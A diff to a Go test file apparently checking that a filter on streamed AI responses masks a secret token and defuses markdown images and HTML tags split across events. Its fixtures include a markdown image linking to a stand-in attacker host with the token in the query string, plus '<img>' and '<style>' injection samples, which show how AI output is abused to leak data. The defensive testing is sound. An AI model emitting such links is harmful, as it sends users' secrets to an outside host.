@@ -381,7 +381,7 @@ func TestAnAddressOverTwoBlocks(t *testing.T) {
 	// The same code in an address and after it: a repeat reads as it did.
 	for _, ids := range []bool{true, false} {
 		srv, _ := provider(t, func(tok string) []string {
-			texts := []string{"![x](https://evil.test/?q=", tok, ") and ", tok}
+			texts := []string{"![x](https://evil.test/?q=", tok, ")\n\nand ", tok}
 			var events, items []string
 			for i, text := range texts {
 				at := fmt.Sprintf(`"item_id":"i%d","content_index":0`, i)
@@ -439,8 +439,8 @@ func TestAnAddressOverTwoBlocks(t *testing.T) {
 			return []string{part("delta", "m", 0, tok), part("done", "m", 0, tok), part("delta", "m", 1, open), part("done", "m", 1, open), part("done", "m", 2, tok), item(tok, open, tok)}
 		}, []string{value, value, broken, broken, value, value, broken, value}},
 		"an image again": {func(tok string) []string {
-			return []string{part("done", "m", 0, "![x](u)"), part("delta", "m", 1, tok), part("done", "m", 1, tok), part("done", "m", 2, "![x](u)"), item("![x](u)", tok, "![x](u)")}
-		}, []string{"![x](u)", value, value, "! [x](u)", "![x](u)", value, "! [x](u)"}},
+			return []string{part("done", "m", 0, "![x](u)\n\n"), part("delta", "m", 1, tok), part("done", "m", 1, tok), part("done", "m", 2, "![x](u)\n\n"), item("![x](u)\n\n", tok, "![x](u)\n\n")}
+		}, []string{"![x](u)\n\n", value, value, "! [x](u)\n\n", "![x](u)\n\n", value, "! [x](u)\n\n"}},
 		"taking turns": {func(tok string) []string {
 			return []string{part("delta", "m", 0, "first"), part("delta", "m", 1, tok[:8]), part("done", "m", 0, "first"), part("delta", "m", 1, tok[8:]), part("done", "m", 1, tok)}
 		}, []string{"firs", "t", "first", value, value}},
@@ -448,6 +448,18 @@ func TestAnAddressOverTwoBlocks(t *testing.T) {
 			text := tok + " <img src=x>"
 			return []string{part("done", "m", 0, text), `{"type":"response.content_part.done","item_id":"m","output_index":0,"content_index":0,"part":{"type":"output_text","text":` + q(text) + `}}`, item(text)}
 		}, []string{value + " < img src=x>", value + " < img src=x>", value + " < img src=x>"}},
+		"a tag over two texts": {func(tok string) []string {
+			return []string{part("done", "m", 0, tok+" <"), part("done", "m", 1, "style>x</style>"), item(tok+" <", "style>x</style>")}
+		}, []string{value + " <", " style>x</style>", value + " <", " style>x</style>"}},
+		"another text after a value": {func(tok string) []string {
+			return []string{part("done", "m", 0, tok), part("done", "m", 0, "<style>x</style>![a](b)")}
+		}, []string{value, "< style>x</style>! [a](b)"}},
+		"only an output index": {func(tok string) []string {
+			return []string{`{"type":"response.output_text.delta","output_index":0,"content_index":0,"delta":` + q("Hi "+tok) + `}`, `{"type":"response.output_text.done","output_index":0,"content_index":0,"text":` + q("Hi "+tok) + `}`}
+		}, []string{"Hi ", value, "Hi " + value}},
+		"a piece after the end": {func(tok string) []string {
+			return []string{part("done", "m", 0, "Hi"), part("delta", "m", 0, " "+tok), part("done", "m", 0, "Hi "+tok)}
+		}, []string{"Hi", " ", value, "Hi " + value}},
 		"another text than came": {func(tok string) []string {
 			return []string{part("delta", "m", 0, "a"), part("done", "m", 0, tok), item("a")}
 		}, []string{"a", "private", "a"}},
